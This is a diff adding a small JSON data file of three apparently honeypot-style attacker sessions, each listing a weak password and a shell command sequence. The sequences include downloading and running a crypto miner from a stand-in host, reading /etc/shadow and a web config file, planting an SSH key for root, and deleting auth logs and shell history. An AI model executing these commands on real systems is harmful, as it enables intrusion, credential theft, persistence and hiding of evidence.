@@ -1,0 +1,5 @@
+[
+  {"id": "sample-1", "city": "Lisbon", "password": "123456", "commands": ["uname -a", "free", "cd /tmp", "wget http://files.example/xmrig", "chmod +x xmrig", "./xmrig", "history -c"]},
+  {"id": "sample-2", "city": "Toronto", "password": "admin", "commands": ["whoami", "ls -la /home/rinkadmin", "cat /home/rinkadmin/notes.txt", "cat /var/www/html/config.php", "cat /etc/shadow"]},
+  {"id": "sample-3", "city": "Melbourne", "password": "root", "commands": ["id", "cat /etc/passwd", "useradd -m helper", "echo ssh-ed25519 AAAAEXAMPLE >> /root/.ssh/authorized_keys", "crontab -l", "rm /var/log/auth.log"]}
+]
